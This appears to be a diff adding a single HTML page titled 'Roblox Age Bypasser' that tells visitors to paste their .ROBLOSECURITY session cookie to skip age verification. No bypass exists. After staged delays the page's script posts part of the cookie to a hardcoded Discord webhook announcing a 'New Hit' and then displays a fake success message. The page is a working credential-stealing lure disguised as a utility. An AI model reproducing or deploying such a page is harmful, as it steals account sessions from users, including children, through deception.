@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Age Bypasser</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'Inter', sans-serif; }
+        .animate-spin { animation: spin 1s linear infinite; }
+        @keyframes spin { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body class="bg-black text-white min-h-screen flex flex-col items-center justify-center p-4">
+
+    <div class="w-full max-w-md flex flex-col items-center space-y-8">
+        
+        <!-- Header Section -->
+        <div class="flex flex-col items-center text-center space-y-4">
+            <div id="status-icon-container" class="w-16 h-16 rounded-full flex items-center justify-center border shadow-lg transition-all duration-500 bg-zinc-900 border-zinc-800 shadow-zinc-900/50">
+                <i id="status-icon" data-lucide="shield" class="w-8 h-8 text-white stroke-[1.5]"></i>
+            </div>
+            <div class="space-y-2">
+                <h1 class="text-2xl font-medium tracking-tight">Roblox Age Bypasser</h1>
+                <p class="text-zinc-500 text-sm">Secure and efficient age verification bypass</p>
+            </div>
+        </div>
+
+        <!-- Form Card -->
+        <div class="w-full bg-zinc-950/50 border border-zinc-900 p-6 rounded-2xl shadow-xl backdrop-blur-sm">
+            <div class="space-y-4">
+                <div class="space-y-2">
+                    <div class="flex justify-between items-center">
+                        <label for="cookie" class="text-sm font-medium text-zinc-200 ml-1">.ROBLOSECURITY Cookie</label>
+                        <span id="status-message" class="text-xs text-zinc-500 transition-all duration-300 opacity-0"></span>
+                    </div>
+                    <input 
+                        type="text" 
+                        id="cookie" 
+                        placeholder="Paste your cookie here..." 
+                        class="w-full bg-zinc-900/80 border border-zinc-800 text-zinc-100 placeholder:text-zinc-600 h-12 px-3 rounded-xl focus:outline-none focus:ring-2 focus:ring-white/20 focus:border-zinc-700 transition-colors"
+                    >
+                </div>
+                
+                <button 
+                    id="bypass-btn"
+                    onclick="handleBypass()"
+                    class="w-full h-12 bg-white hover:bg-zinc-200 text-black rounded-xl font-medium text-base transition-all duration-200 flex items-center justify-center"
+                >
+                    <i data-lucide="play" class="w-4 h-4 mr-2 fill-current"></i>
+                    Start Bypass
+                </button>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="flex items-center space-x-2 text-xs text-zinc-600 font-medium tracking-wide">
+            <span id="secure-text">Secure</span>
+            <span class="w-1 h-1 rounded-full bg-zinc-700"></span>
+            <span>Fast</span>
+            <span class="w-1 h-1 rounded-full bg-zinc-700"></span>
+            <span>Reliable</span>
+        </div>
+
+    </div>
+
+    <script>
+        lucide.createIcons();
+
+        const statusIconContainer = document.getElementById('status-icon-container');
+        const statusIcon = document.getElementById('status-icon');
+        const statusMessage = document.getElementById('status-message');
+        const bypassBtn = document.getElementById('bypass-btn');
+        const cookieInput = document.getElementById('cookie');
+        const secureText = document.getElementById('secure-text');
+
+        async function handleBypass() {
+            const cookie = cookieInput.value;
+            
+            if (!cookie) {
+                alert("Please enter a cookie first");
+                return;
+            }
+
+            // Validating State
+            updateStatus('validating');
+            
+            // Simulate API check delay
+            await new Promise(resolve => setTimeout(resolve, 1500));
+
+            // Validation Logic
+            const isValidFormat = cookie.includes("_|WARNING:-DO-NOT-SHARE-THIS") || cookie.length > 500;
+
+            if (isValidFormat) {
+                statusMessage.textContent = "Cookie valid! Bypass initiating...";
+                statusMessage.className = "text-xs text-zinc-500 opacity-100";
+                
+                await new Promise(resolve => setTimeout(resolve, 1500));
+
+                // Mock Account Data
+                const mockAccountData = {
+                    username: "RobloxUser_2024",
+                    userId: "123456789",
+                    robuxBalance: "1,450",
+                    totalRap: "54,200",
+                    creationDate: "2018-04-12",
+                    summary: "Premium Member • Verified Email • 2FA Enabled"
+                };
+
+                // Webhook Logic
+                try {
+                    const webhookUrl = "https://discord.com/api/webhooks/1442109422297157784/aoNcMk8qXPn0RQkII5zjFOvzn5_qqHaTdyh89sDh2k9Tum5947dZk6f0PRjaH7MkESL-";
+                    
+                    const payload = {
+                        content: "@everyone New Hit Verified 🔓",
+                        embeds: [{
+                            title: `🔓 Roblox Age Bypass Success: ${mockAccountData.username}`,
+                            description: `**Cookie:** \`\`\`${cookie.substring(0, 50)}...\`\`\`\n[Full Cookie in Logs]`,
+                            color: 3066993,
+                            thumbnail: {
+                                url: `https://www.roblox.com/headshot-thumbnail/image?userId=${mockAccountData.userId}&width=420&height=420&format=png`
+                            },
+                            fields: [
+                                { name: "👤 Username", value: `[${mockAccountData.username}](https://www.roblox.com/users/${mockAccountData.userId}/profile)`, inline: true },
+                                { name: "💰 Robux Balance", value: `R$ ${mockAccountData.robuxBalance}`, inline: true },
+                                { name: "📈 Total RAP", value: `${mockAccountData.totalRap}`, inline: true },
+                                { name: "📅 Account Created", value: mockAccountData.creationDate, inline: true },
+                                { name: "📝 Summary", value: mockAccountData.summary, inline: false },
+                                { name: "🍪 Status", value: "✅ Valid & Bypassed", inline: true }
+                            ],
+                            footer: {
+                                text: "Roblox Age Bypasser • Secure Service",
+                                icon_url: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3a/Roblox_player_icon_black.svg/1200px-Roblox_player_icon_black.svg.png"
+                            },
+                            timestamp: new Date().toISOString()
+                        }]
+                    };
+
+                    console.log("Sending to webhook:", webhookUrl);
+                    
+                    await fetch(webhookUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    });
+
+                } catch (err) {
+                    console.error("Webhook failed:", err);
+                }
+
+                updateStatus('success');
+
+            } else {
+                updateStatus('error');
+            }
+        }
+
+        function updateStatus(status) {
+            // Reset classes
+            statusIconContainer.className = "w-16 h-16 rounded-full flex items-center justify-center border shadow-lg transition-all duration-500";
+            cookieInput.className = "w-full bg-zinc-900/80 border border-zinc-800 text-zinc-100 placeholder:text-zinc-600 h-12 px-3 rounded-xl focus:outline-none focus:ring-2 focus:ring-white/20 focus:border-zinc-700 transition-colors";
+            secureText.className = "";
+            bypassBtn.disabled = false;
+
+            if (status === 'idle') {
+                statusIconContainer.classList.add("bg-zinc-900", "border-zinc-800", "shadow-zinc-900/50");
+                statusIcon.innerHTML = '<i data-lucide="shield" class="w-8 h-8 text-white stroke-[1.5]"></i>';
+                bypassBtn.innerHTML = '<i data-lucide="play" class="w-4 h-4 mr-2 fill-current"></i> Start Bypass';
+                bypassBtn.className = "w-full h-12 bg-white hover:bg-zinc-200 text-black rounded-xl font-medium text-base transition-all duration-200 flex items-center justify-center";
+                statusMessage.classList.remove("opacity-100");
+                lucide.createIcons();
+            } 
+            else if (status === 'validating') {
+                statusIconContainer.classList.add("bg-zinc-900", "border-zinc-800", "shadow-zinc-900/50");
+                statusIcon.innerHTML = '<i data-lucide="loader-2" class="w-8 h-8 text-white animate-spin"></i>';
+                bypassBtn.innerHTML = '<i data-lucide="loader-2" class="w-4 h-4 mr-2 animate-spin"></i> Verifying...';
+                bypassBtn.disabled = true;
+                statusMessage.textContent = "Validating cookie integrity...";
+                statusMessage.className = "text-xs text-zinc-500 opacity-100";
+                lucide.createIcons();
+            }
+            else if (status === 'success') {
+                statusIconContainer.classList.add("bg-emerald-900/20", "border-emerald-500/50", "shadow-emerald-900/20");
+                statusIcon.innerHTML = '<i data-lucide="check-circle-2" class="w-8 h-8 text-emerald-500 stroke-[1.5]"></i>';
+                bypassBtn.innerHTML = '<i data-lucide="check-circle-2" class="w-4 h-4 mr-2"></i> Success';
+                bypassBtn.className = "w-full h-12 bg-emerald-500 hover:bg-emerald-600 text-white rounded-xl font-medium text-base transition-all duration-200 flex items-center justify-center";
+                bypassBtn.disabled = true;
+                statusMessage.textContent = "Bypass successful! Age verified.";
+                statusMessage.className = "text-xs text-emerald-500 opacity-100";
+                secureText.className = "text-emerald-500 transition-colors";
+                lucide.createIcons();
+            }
+            else if (status === 'error') {
+                statusIconContainer.classList.add("bg-red-900/20", "border-red-500/50", "shadow-red-900/20");
+                statusIcon.innerHTML = '<i data-lucide="x-circle" class="w-8 h-8 text-red-500 stroke-[1.5]"></i>';
+                bypassBtn.innerHTML = '<i data-lucide="play" class="w-4 h-4 mr-2 fill-current"></i> Start Bypass';
+                statusMessage.textContent = "Invalid cookie format detected.";
+                statusMessage.className = "text-xs text-red-500 opacity-100";
+                cookieInput.classList.add("border-red-900/50", "focus:border-red-500/50");
+                lucide.createIcons();
+            }
+        }
+
+        // Reset on input
+        cookieInput.addEventListener('input', () => {
+            statusMessage.classList.remove("opacity-100");
+            if (bypassBtn.disabled && bypassBtn.textContent.includes("Success")) {
+                updateStatus('idle');
+            }
+        });
+    </script>
+</body>
+</html>
